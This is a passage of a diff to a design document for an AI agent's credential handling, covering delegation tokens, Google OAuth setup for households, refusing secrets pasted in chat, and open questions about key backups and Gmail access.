+| Shared rooms default to the agent's own identity; a personal credential only after its owner is asked, attributed (Claude Tag) | **Adapt** | §6, §7. One owner per credential (ruling), so an agent's own account is a person-owned connection shared into rooms. Personal connections ask once per chat and are attributed on the turn; other people's messages are outside content. |
+| Delegation as an explicit, expiring, revocable record; run-scoped short-lived tokens (Vault leases, Pipedream connect tokens) | **Adopt**; per-use approval deferred | §7 delegation, `RunGrant`, access tokens only (Google's 100-refresh-token cap makes per-run refresh tokens harmful). Per-use owner approval comes with send delegation. |
+| Published, never-verified Google client for a household (Home Assistant's documented path) | **Adopt** | §3f's guided path. Hermes's Google setup omits the 7-day Testing expiry, the likely cause of its weekly breakage. |
+| Accept secrets in chat and scrub afterwards (vaultknox); disconnect without upstream revoke (`claude mcp remove`) | **Reject** | §3e refuses before storing; §2 revokes upstream on removal. |
 
 ## Questions for Jeff
 
@@ -565,8 +691,9 @@ With a throwaway Google account and a self-made Google Cloud project, following 
 4. **Backups without keys.** Recommendation: take the Data Protection ring out of the backup set (a restore
    signs everyone out) and back up the KEK only as the recovery key the operator stores. The alternative,
    an encrypted key file in the set, is convenient and is the thing a backup thief wants.
-5. **Gmail's default path.** Recommendation: offer Google OAuth as recommended (scoped, calendar included)
-   and an app password as the quick start (mail only, whole mailbox), side by side with the trade-off. The
+5. **Gmail's default path.** Recommendation: offer Google OAuth through the household path as recommended
+   (scoped, calendar included) and an app password as the quick start (mail only, whole mailbox), side by
+   side with the trade-off. The
    alternative is OAuth only, which is the painful setup this design is trying not to require.
 6. **Room shares in v1.** Recommendation: yes, read-only, owner opt-in, shown in the room's settings, so a
    family calendar brief can post in a shared room. The alternative is to defer and have such briefs go to
